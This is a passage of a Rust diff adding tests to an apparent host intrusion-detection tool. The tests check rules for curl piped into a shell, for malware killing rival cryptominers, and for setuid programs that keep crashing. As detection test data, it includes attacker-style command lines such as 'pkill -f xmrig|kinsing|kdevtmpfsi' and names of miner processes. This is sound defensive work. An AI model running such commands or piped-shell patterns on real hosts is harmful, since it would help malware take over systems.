+        let users = HashMap::new();
+        let see = |c: &Child, name: &str| {
+            for _ in 0..500 {
+                let p = read_proc(c.id(), &users);
+                if p.is_some_and(|p| p.name == name && !p.cmdline.is_empty()) {
+                    return capture(c.id(), &users, 0).unwrap();
+                }
+                std::thread::sleep(Duration::from_millis(10));
+            }
+            panic!("{} did not start", name);
+        };
+        let mut a = Command::new(&curl)
+            .args(["-c", "sleep 20; :"])
+            .stdout(Stdio::piped())
+            .spawn()
+            .unwrap();
+        let out = a.stdout.take().unwrap();
+        let mut b = Command::new("sh").stdin(Stdio::from(out)).spawn().unwrap();
+        let (sender, shell) = (see(&a, "curl"), see(&b, "sh"));
+        let running = (pipe_of_running(&sender.p), pipe_of_running(&shell.p));
+
+        // `curl ... | while read x` typed at a prompt: the loop runs in a
+        // copy of the shell, on the pipe, and is no program of its own.
+        let mut prompt = Command::new("sh").stdin(Stdio::piped()).spawn().unwrap();
+        let mut typed = prompt.stdin.take().unwrap();
+        std::io::Write::write_all(&mut typed, b"sleep 20 | while read x; do :; done\n").unwrap();
+        let mut copy = None;
+        for _ in 0..500 {
+            let all = list();
+            copy = all
+                .into_iter()
+                .find(|p| p.ppid == prompt.id() && p.name == "sh" && pipe_at(p.pid, 0).is_some());
+            if copy.is_some() {
+                break;
+            }
+            std::thread::sleep(Duration::from_millis(10));
+        }
+        let copied = copy
+            .as_ref()
+            .map(|c| (c.cmdline.clone(), pipe_of_running(c)));
+        for c in [&mut a, &mut b, &mut prompt] {
+            let _ = c.kill();
+            let _ = c.wait();
+        }
+        let _ = std::fs::remove_dir_all(&dir);
+
+        // (What this process itself starts is not looked at.)
+        let pass = [shell, sender].map(|mut c| {
+            c.p.ppid = 50;
+            c.ancestors.clear();
+            c
+        });
+        assert_eq!(piped(&pass).len(), 1);
+        assert!(running.0.is_some() && running.0 == running.1);
+        assert_eq!(copied, Some(("sh".to_string(), None)));
+    }
+
+    fn killing(pass: &[Captured], cfg: &Config) -> Vec<Finding> {
+        let mut f = ProcMon::default().scan_with(cfg, &mut [], pass, |_| None);
+        f.retain(|f| f.rule == "proc.kills_rivals");
+        f
+    }
+
+    #[test]
+    fn malware_killing_its_rivals() {
+        let mut cfg = Config::default();
+        let script = cmd(50, 40, "bash /srv/i.sh");
+        let run = |pid, c: &str| cap(cmd(pid, 50, c), &[&script], None);
+        let three = [
+            run(60, "pkill -9 -f kinsing"),
+            run(61, "killall xmrig"),
+            run(62, "pkill -f [k]worker|/tmp/ccminer"),
+        ];
+        let f = killing(&three, &cfg);
+        assert_eq!(f.len(), 1);
+        assert_eq!(f[0].severity, Severity::High);
+        assert_eq!(f[0].evidence["killed"], "ccminer, kinsing, xmrig");
+        assert_eq!(f[0].evidence["pid"], "50");
+        assert_eq!(f[0].key, "proc.kills_rivals|50|500");
+        // All in one, Debian's link to pgrep, and through sudo.
+        let mut one = run(60, "pkill -f xmrig|kinsing|kdevtmpfsi");
+        one.p.name = "pgrep".into();
+        one.p.exe = "/usr/bin/pgrep".into();
+        assert_eq!(killing(&[one], &cfg).len(), 1);
+        let sudo = |pid, name: &str| {
+            let s = cmd(pid + 100, 50, &format!("sudo pkill {}", name));
+            cap(
+                cmd(pid, pid + 100, &format!("pkill {}", name)),
+                &[&s, &script],
+                None,
+            )
+        };
+        let f = killing(
+            &[sudo(60, "xmrig"), sudo(61, "minerd"), sudo(62, "kinsing")],
+            &cfg,
+        );
+        assert_eq!(f[0].evidence["pid"], "50");
+        // The script is gone already, but its id is known.
+        let gone = |pid, c: &str| cap(cmd(pid, 50, c), &[], None);
+        let f = killing(
+            &[
+                gone(60, "pkill xmrig"),
+                gone(61, "pkill minerd"),
+                gone(62, "pkill kinsing"),
+            ],
+            &cfg,
+        );
+        assert_eq!(f[0].evidence["pid"], "50");
+
+        let quiet = |pass: &[Captured], cfg: &Config| {
+            let f = killing(pass, cfg);
+            assert!(f.is_empty(), "{:?}", f);
+        };
+        let many: Vec<Captured> = (0..50).map(|i| run(60 + i, "pkill -f myapp")).collect();
+        quiet(&many, &cfg);
+        let same: Vec<Captured> = (0..5).map(|i| run(60 + i, "pkill xmrig")).collect();
+        quiet(&same, &cfg);
+        // One infection, cleaned up.
+        quiet(
+            &[run(60, "pkill kinsing"), run(61, "pkill kdevtmpfsi")],
+            &cfg,
+        );
+        // Looking for them is not killing them.
+        for tool in ["grep -E", "pgrep -f", "pkill -0 -f"] {
+            quiet(&[run(60, &format!("{} xmrig|kinsing|minerd", tool))], &cfg);
+        }
+        // Parts of other words.
+        quiet(&[run(60, "pkill -f xmrigger|kinsingly|myminerd")], &cfg);
+        // Three parents, and what was left to init.
+        let of = |pid: u32, c: &str| {
+            let parent = cmd(pid + 100, 1, "bash");
+            cap(cmd(pid, pid + 100, c), &[&parent], None)
+        };
+        quiet(
+            &[
+                of(60, "pkill xmrig"),
+                of(61, "pkill minerd"),
+                of(62, "pkill kinsing"),
+            ],
+            &cfg,
+        );
+        let init = proc(1, 0, "systemd", "/usr/lib/systemd/systemd", "/sbin/init");
+        quiet(
+            &[cap(
+                cmd(60, 1, "pkill -f xmrig|kinsing|minerd"),
+                &[&init],
+                None,
+            )],
+            &cfg,
+        );
+        quiet(
+            &[cap(cmd(60, 0, "pkill -f xmrig|kinsing|minerd"), &[], None)],
+            &cfg,
+        );
+        cfg.allow.process_names = vec!["pkill".into(), "killall".into()];
+        quiet(&three, &cfg);
+    }
+
+    /// Where only the opened file is reported, `pkill` is gone long before the
+    /// next pass could read whom it was told to kill.
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn whom_pkill_kills_is_read_as_it_starts() {
+        use std::io::Write;
+        use std::process::{Command, Stdio};
+        let d = std::env::temp_dir().join(format!("tripvex-pkill-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&d);
+        std::fs::create_dir_all(&d).unwrap();
+        let pkill = d.join("pkill");
+        let copied = Command::new("cp").arg("/bin/sh").arg(&pkill).status();
+        assert!(copied.unwrap().success());
+        let path = std::fs::canonicalize(&pkill).unwrap();
+        let path = path.to_str().unwrap();
+        let run = |late: bool| {
+            let mut child = Command::new("sh")
+                .args(["-c", r#"read x; exec "$0" -c 'sleep 5; true' xmrig"#, path])
+                .stdin(Stdio::piped())
+                .spawn()
+                .unwrap();
+            std::thread::sleep(Duration::from_millis(50));
+            child.stdin.take().unwrap().write_all(b"\n").unwrap();
+            if late {
+                std::thread::sleep(Duration::from_millis(200));
+            }
+            let c = capture_opened(
+                child.id(),
+                path,
+                None,
+                &HashMap::new(),
+                0,
+                &mut Trail::default(),
+                false,
+            );
+            let _ = child.kill();
+            child.wait().unwrap();
+            c.unwrap().1.unwrap().p
+        };
+        // It is waited for 5 ms: on a busy machine not always enough.
+        let p = (0..50).map(|_| run(false)).find(|p| !p.cmdline.is_empty());
+        assert_eq!(rivals_killed(&p.unwrap()), ["xmrig"]);
+        assert_eq!(rivals_killed(&run(true)), ["xmrig"]);
+        let _ = std::fs::remove_dir_all(&d);
+    }
+
+    /// What only the next pass can judge: whose session it was is asked now.
+    #[test]
+    fn who_a_later_finding_may_name() {
+        let script = cmd(50, 40, "bash /srv/i.sh");
+        let shell = cmd(40, 30, "bash");
+        let named = |c: &Captured| named_later(c).map(|(p, a)| (p.pid, a.len()));
+        let up = [&script, &shell];
+        assert_eq!(
+            named(&cap(cmd(60, 50, "pkill -f xmrig"), &up, None)),
+            Some((50, 1))
+        );
+        let sudo = cmd(55, 50, "sudo pkill xmrig");
+        let all = [&sudo, &script, &shell];
+        assert_eq!(
+            named(&cap(cmd(60, 55, "pkill xmrig"), &all, None)),
+            Some((50, 1))
+        );
+        assert_eq!(named(&cap(cmd(60, 50, "pkill xmrig"), &[], None)), None);
+        assert_eq!(named(&cap(cmd(60, 50, "pkill myapp"), &up, None)), None);
+        let of = |c: &str, pipe| named(&cap(cmd(60, 50, c), &up, pipe));
+        assert_eq!(of("sh", Some(7)), Some((60, 2)));
+        // Every cron job and pipeline has one of these.
+        assert_eq!(of("sh", None), None);
+        assert_eq!(of("sh /srv/job.sh", Some(7)), None);
+        assert_eq!(of("curl https://example.com/", Some(7)), None);
+    }
+
+    #[test]
+    fn rivals_count_within_half_a_minute() {
+        let cfg = Config::default();
+        let script = cmd(50, 40, "bash /srv/i.sh");
+        let t = Instant::now();
+        let at = |secs: [u64; 3]| {
+            let mut k = Kills::default();
+            let mut n = 0;
+            for (s, name) in secs.into_iter().zip(["xmrig", "minerd", "kinsing"]) {
+                let now = t + Duration::from_secs(s);
+                k.note(
+                    &cmd(60, 50, &format!("pkill {}", name)),
+                    &[&script],
+                    &cfg,
+                    now,
+                );
+                n += k.judged(now).len();
+            }
+            n
+        };
+        assert_eq!(at([0, 10, 29]), 1);
+        assert_eq!(at([0, 20, 40]), 0);
+        let mut k = Kills::default();
+        for i in 0..5000 {
+            k.note(&cmd(i, i + 2, "pkill xmrig"), &[], &cfg, t);
+        }
+        assert!(k.0.len() <= Kills::MAX);
+    }
+
+    fn crash(exe: &str, uid: u32, ms: u64) -> Event {
+        Event {
+            kind: Kind::Crash { sig: 11, uid, ms },
+            proc: proc(70, 50, basename(exe), exe, exe),
+            parent: Some(cmd(50, 40, "bash")),
+            auid: Some(uid),
+        }
+    }
+
+    #[test]
+    fn a_setuid_program_that_keeps_crashing() {
+        let cfg = Config::default();
+        let su = |ms| crash("/usr/bin/su", 1000, ms);
+        const T: u64 = 1_700_000_000_000;
+        // One is only recorded.
+        let mut m = ProcMon::default();
+        let f = m.scan_crashes(&cfg, &[su(T)]);
+        assert_eq!(f.len(), 1);
+        assert_eq!(
+            (f[0].rule.as_str(), f[0].severity),
+            ("proc.suid_crash", Severity::Low)
+        );
+        assert!(f[0].severity < cfg.alert.min_severity);
+        let one = f[0].key.clone();
+        // The second says nothing new, the third does, in whichever pass.
+        assert!(m.scan_crashes(&cfg, &[su(T + 1000)]).is_empty());
+        let f = m.scan_crashes(&cfg, &[su(T + 2000)]);
+        assert_eq!(f[0].severity, Severity::High);
+        assert_eq!(f[0].evidence["crashes"], "3");
+        assert_eq!(f[0].evidence["signal"], "SIGSEGV (11)");
+        assert_eq!(f[0].evidence["parent"], "bash");
+        assert_ne!(f[0].key, one, "the first must not silence it");
+        // A flood in one pass is one report.
+        let flood: Vec<Event> = (0..500).map(|i| su(T + i)).collect();
+        assert_eq!(ProcMon::default().scan_crashes(&cfg, &flood).len(), 1);
+
+        let none_high = |events: &[Event]| {
+            let f = ProcMon::default().scan_crashes(&cfg, events);
+            assert!(f.iter().all(|f| f.severity == Severity::Low), "{:?}", f);
+        };
+        none_high(&[su(T), su(T + 1000)]);
+        none_high(&[su(T), su(T + 100_000), su(T + 200_000)]);
+        // Two users, and two programs.
+        let sudo = crash("/usr/bin/sudo", 1000, T);
+        none_high(&[su(T), su(T + 1), sudo, crash("/usr/bin/su", 1001, T)]);
+        let mut m = ProcMon::default();
+        for i in 0..5000 {
+            m.scan_crashes(&cfg, &[crash("/usr/bin/su", i, T)]);
+        }
+        assert!(m.crashes.len() <= 256);
+        let mut cfg = Config::default();
+        cfg.allow.process_paths = vec!["/usr/bin/su".into()];
+        let f = ProcMon::default().scan_crashes(&cfg, &[su(T), su(T), su(T)]);
+        assert!(f.is_empty());
+    }
+
+    /// Nothing new contains a host, and what is on by default is what
+    /// was decided to be.
+    #[test]
+    fn severity_and_profile_of_the_new_rules() {
+        let cfg = Config::default();
+        for (rule, on) in [
+            ("proc.suid_crash", true),
+            ("proc.kills_rivals", true),
+            ("proc.service_dropped_exe", false),
+            ("proc.piped_shell", false),
+            ("proc.hidden_exe", false),
+            ("proc.lolbin", false),
+        ] {
+            let f = vec![Finding::new(rule, Severity::High, "x")];
+            let kept = crate::detect::apply_rule_overrides(&cfg, f);
+            assert_eq!(!kept.is_empty(), on, "{}", rule);
+            assert!(Severity::High < cfg.response.min_severity);
+        }
+    }
+}
+
+#[cfg(test)]
 mod socket_tests {
     use super::*;
 
@@ -3545,6 +5257,7 @@ mod socket_tests {
             ancestors: vec![php.clone()],
             program: Some((1, 2, "sh".into())),
             socket: None,
+            pipe: None,
         };
         let f = mon.scan_with(&cfg, &mut [php.clone()], std::slice::from_ref(&c), |_| None);
         assert!(f.iter().any(|f| f.rule == "proc.service_shell"), "{:?}", f);
